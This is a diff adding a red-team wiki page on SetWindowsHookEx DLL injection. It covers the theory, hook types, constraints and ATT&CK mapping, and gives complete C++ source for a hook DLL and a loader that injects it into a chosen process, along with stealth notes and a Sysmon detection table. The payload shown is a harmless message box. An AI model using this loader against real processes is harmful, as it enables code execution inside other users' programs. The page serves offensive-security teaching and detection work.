@@ -1,6 +1,210 @@
 ---
-title: "SetWindowHookEx Injection"
-wip: true
-icon: Construction
+title: "SetWindowsHookEx Injection"
+description: "Using the Windows hook chain to have the target map and execute an attacker DLL"
 ---
 
+## Theory
+
+**SetWindowsHookEx injection** abuses a documented Windows feature: `SetWindowsHookEx` installs a hook procedure into a hook chain, and when the hook applies to a thread in another process, Windows maps the DLL containing the hook procedure into that process. The hook procedure then runs in the target's context whenever the hooked event occurs.
+
+Microsoft's own documentation states the mechanism plainly: *"SetWindowsHookEx can be used to inject a DLL into another process."* There is no separate injection API, no remote thread, and no allocation of executable memory in the target - the loader maps a normal DLL, just as it would for any hook.
+
+### Why the DLL is required
+
+`SetWindowsHookExW` takes four arguments:
+
+```cpp
+HHOOK SetWindowsHookExW(
+    int       idHook,     // hook type, e.g. WH_GETMESSAGE
+    HOOKPROC  lpfn,       // pointer to the hook procedure
+    HINSTANCE hmod,       // DLL containing lpfn
+    DWORD     dwThreadId  // 0 = global, otherwise a thread ID
+);
+```
+
+If `dwThreadId` is zero, or identifies a thread created by another process, `lpfn` **must** point to a hook procedure in a DLL. That is the injection primitive: the hook procedure cannot live in the injector's own address space, so Windows has to map the DLL into the target.
+
+For a thread created by the current process, `lpfn` can point to code in the current process and `hmod` must be `NULL`; that is the non-injection use of the API.
+
+### Hook types that inject
+
+| Hook | Scope | Injectable? |
+|---|---|---|
+| `WH_GETMESSAGE` | Thread or global | Yes - called when the target retrieves a message |
+| `WH_CALLWNDPROC` | Thread or global | Yes - called before a message reaches a window procedure |
+| `WH_CALLWNDPROCRET` | Thread or global | Yes - called after a window procedure returns |
+| `WH_KEYBOARD` | Thread or global | Yes - called on keyboard messages |
+| `WH_MOUSE` | Thread or global | Yes - called on mouse messages |
+| `WH_KEYBOARD_LL` / `WH_MOUSE_LL` | Global only | No - low-level hooks are called on the installing thread, not injected into the target |
+| `WH_JOURNAL*` | Global only | Unsupported on Windows 11; not a practical injection path |
+
+`WH_GETMESSAGE` and `WH_CALLWNDPROC` are the usual choices because they are message-driven and have no input-device dependency. A message posted to the target thread is enough to trigger them.
+
+### Message-loop and scope constraints
+
+* **The target must pump messages.** A process with no GUI thread and no message loop never calls the hook. `EnumWindows`/`GetWindowThreadProcessId` is a practical way to find a GUI thread in the target.
+* **Global hooks affect every GUI thread in the same desktop.** `dwThreadId = 0` installs the hook into all existing threads in the calling thread's desktop, which means the DLL is mapped broadly. That is loud and may hit processes you did not intend to touch.
+* **Thread-specific hooks are narrower.** Passing the target's thread ID maps the DLL only into that thread's process when the hook is installed or the thread next processes a message.
+* **Bitness must match.** A 32-bit hook DLL cannot be injected into a 64-bit process, and vice versa. Windows documents this explicitly; the 32-bit and 64-bit hook DLLs must have different names if both are used.
+* **Integrity levels apply.** A lower-integrity process cannot hook a higher-integrity process (UIPI). The injector needs the same or higher integrity than the target.
+* **Extension-point policy.** `ProcessExtensionPointDisablePolicy` (`DisableExtensionPoints`) blocks global, non-thread-targeted hooks, AppInit_DLLs, LSPs and legacy IMEs. Thread-targeted hooks still work. Chromium-based processes commonly enable this mitigation.
+* **The DLL stays mapped while the hook is installed.** `UnhookWindowsHookEx` removes the hook; the module may remain loaded until its reference count drops.
+
+### ATT&CK mapping
+
+The closest ATT&CK mapping is **[T1055.001 - Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001/)**: the DLL is injected into a live process, even though the mechanism is a legitimate hook API rather than `CreateRemoteThread`. The Malware Behavior Catalog has a more granular entry, **E1055.m01 - Hook Injection via SetWindowsHookEx**. Do not confuse this with **T1055.011 - Extra Window Memory Injection**, which abuses window extra memory, not hook chains.
+
+## Practice
+
+### The hook DLL
+
+The DLL exports a hook procedure. The payload can run in `DllMain` when the DLL is mapped, or in the hook procedure when the target processes a message. Running it in the hook procedure gives a clear trigger and keeps `DllMain` minimal.
+
+```cpp
+// hook.cpp - build as a DLL
+#include <windows.h>
+
+static bool g_ran = false;
+
+extern "C" __declspec(dllexport)
+LRESULT CALLBACK GetMsgProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode == HC_ACTION && !g_ran) {
+        g_ran = true;
+        // This executes in the target process.
+        MessageBoxA(nullptr, "hook payload", "SetWindowsHookEx", MB_OK);
+    }
+    return CallNextHookEx(nullptr, nCode, wParam, lParam);
+}
+
+BOOL WINAPI DllMain(HINSTANCE hinst, DWORD reason, LPVOID) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(hinst);
+    }
+    return TRUE;
+}
+```
+
+Build it as a DLL:
+
+```bash
+x86_64-w64-mingw32-g++ -shared -o hook.dll hook.cpp
+```
+
+<Callout type="warn">
+
+`CallNextHookEx` is not optional in practice. If the hook procedure does not pass the event down the chain, other hooks - including ones belonging to the target or to security products - stop receiving notifications, and the target can misbehave. A hook that returns without chaining is a stability and stealth problem.
+
+</Callout>
+
+### The loader
+
+The loader finds a GUI thread in the target, loads the hook DLL locally to resolve the exported procedure, installs the hook, posts a message to trigger it, and unhooks.
+
+```cpp
+#include <windows.h>
+#include <iostream>
+#include <string>
+
+struct EnumCtx {
+    DWORD pid;
+    DWORD tid;
+};
+
+BOOL CALLBACK EnumWindowsProc(HWND hwnd, LPARAM lp) {
+    auto* ctx = reinterpret_cast<EnumCtx*>(lp);
+    DWORD pid = 0;
+    DWORD tid = GetWindowThreadProcessId(hwnd, &pid);
+    if (pid == ctx->pid && tid != 0) {
+        ctx->tid = tid;
+        return FALSE; // stop enumerating
+    }
+    return TRUE;
+}
+
+int main(int argc, char* argv[]) {
+    if (argc != 2) {
+        std::cerr << "usage: hookloader.exe <pid>\n";
+        return 1;
+    }
+
+    DWORD pid = static_cast<DWORD>(std::stoul(argv[1]));
+    EnumCtx ctx{pid, 0};
+    EnumWindows(EnumWindowsProc, reinterpret_cast<LPARAM>(&ctx));
+    if (ctx.tid == 0) {
+        std::cerr << "no GUI thread found for PID " << pid << "\n";
+        return 1;
+    }
+
+    HMODULE hDll = LoadLibraryW(L"C:\\path\\to\\hook.dll");
+    if (!hDll) {
+        std::cerr << "LoadLibraryW failed: " << GetLastError() << "\n";
+        return 1;
+    }
+
+    auto proc = reinterpret_cast<HOOKPROC>(
+        GetProcAddress(hDll, "GetMsgProc"));
+    if (!proc) {
+        std::cerr << "GetProcAddress(GetMsgProc) failed\n";
+        return 1;
+    }
+
+    HHOOK hook = SetWindowsHookExW(WH_GETMESSAGE, proc, hDll, ctx.tid);
+    if (!hook) {
+        std::cerr << "SetWindowsHookExW failed: " << GetLastError() << "\n";
+        return 1;
+    }
+
+    // Trigger WH_GETMESSAGE in the target thread.
+    PostThreadMessageW(ctx.tid, WM_NULL, 0, 0);
+
+    Sleep(5000); // give the target time to process the message
+
+    UnhookWindowsHookEx(hook);
+    FreeLibrary(hDll);
+    return 0;
+}
+```
+
+### How the trigger works
+
+`WH_GETMESSAGE` is called when the target thread calls `GetMessage` or `PeekMessage`. Posting `WM_NULL` to the thread places a message in its queue; the next `GetMessage` retrieves it, the hook chain runs, and `GetMsgProc` executes in the target process. `WH_CALLWNDPROC` is similar but is triggered by a message being sent to a window procedure, which may require a valid window handle rather than a thread message.
+
+### Practical notes
+
+* **Find the right thread.** `EnumWindows` only sees top-level windows. A process without a visible window may still have a GUI thread, but you need a different enumeration (for example, `EnumThreadWindows` once you have candidate thread IDs). If there is no message loop, this technique does not apply.
+* **The DLL must be accessible to the target.** A path only the injector can read will fail when the target's loader tries to map it. Use a local path or a UNC path the target can reach.
+* **The hook proc address is resolved locally.** `GetProcAddress` returns the address in the injector's mapping; `SetWindowsHookEx` uses the DLL handle and the procedure offset to find the same export in the target's mapping. The addresses do not have to be numerically equal.
+* **Keep the injector alive?** For matched bitness and an in-process hook, the hook runs in the target; the injector can exit after unhooking. For a global 32-bit hook on 64-bit Windows, some hooks are called in the installing process, and that process must keep pumping messages or it can block the target - an architecture-specific behavior documented by Microsoft.
+* **Do not `FreeLibrary` while hooks may still fire.** Unhook first, and give already-queued hook calls time to drain; otherwise the target can call into unmapped code.
+
+### Related techniques
+
+For a loader-mediated injection see [DLL injection](/redteam/weapon/code-and-process-injection/dll-injection); for a memory-only image see [reflective DLL injection](/redteam/weapon/code-and-process-injection/reflective-dll-injection); for a trigger on an existing thread see [APC injection](/redteam/weapon/code-and-process-injection/ntqueueapcthread-and-nttestalert-shellcode-execution). The hook chain is unusual in that it needs a GUI message loop and produces an image load without a remote thread.
+
+## Detection
+
+| Indicator | Source |
+|---|---|
+| Hook DLL loaded into an unexpected GUI process | Sysmon event **7** (ImageLoad): `ImageLoaded` path outside `System32`, unsigned or atypical for that process |
+| No remote thread despite a DLL load | Sysmon event **8** is absent - a hook injection does not call `CreateRemoteThread` |
+| DLL appears in the target's module list | `EnumProcessModules`, Process Explorer, memory forensics - the hook DLL is a normal loaded module |
+| `SetWindowsHookEx` call from an unusual process | EDR/user32 API telemetry; no standard Windows event records the call itself |
+| Hook DLL mapped into many GUI processes | Correlated Sysmon **7** events across processes after a global (`dwThreadId = 0`) hook |
+| Hook chain interference | Target instability, missed input, or a hook procedure that does not call `CallNextHookEx` |
+
+<Callout type="info">
+
+The detection profile is the inverse of [CreateRemoteThread injection](/redteam/weapon/code-and-process-injection/createremotethread-injection): there is an image load, but no remote thread. If a GUI process suddenly loads a DLL it never loads normally, and there is no corresponding `CreateRemoteThread` event, the hook chain is a plausible explanation.
+
+</Callout>
+
+## Resources
+
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-setwindowshookexw" title="SetWindowsHookExW function | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/win32/winmsg/hooks" title="Hooks | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://www.ired.team/offensive-security/code-injection-process-injection/setwindowhookex-code-injection" title="SetWindowHookEx Code Injection | Red Team Notes" description="www.ired.team" />
+<ResourceCard href="https://attack.mitre.org/techniques/T1055/" title="Process Injection, T1055 - MITRE ATT&CK" description="attack.mitre.org" />
+
+<Card href="/redteam/weapon/code-and-process-injection/dll-injection" title="DLL Injection" />
+<Card href="/redteam/weapon/code-and-process-injection/createremotethread-injection" title="CreateRemoteThread Injection" />
+<Card href="/redteam/weapon/code-and-process-injection/reflective-dll-injection" title="Reflective DLL Injection" />
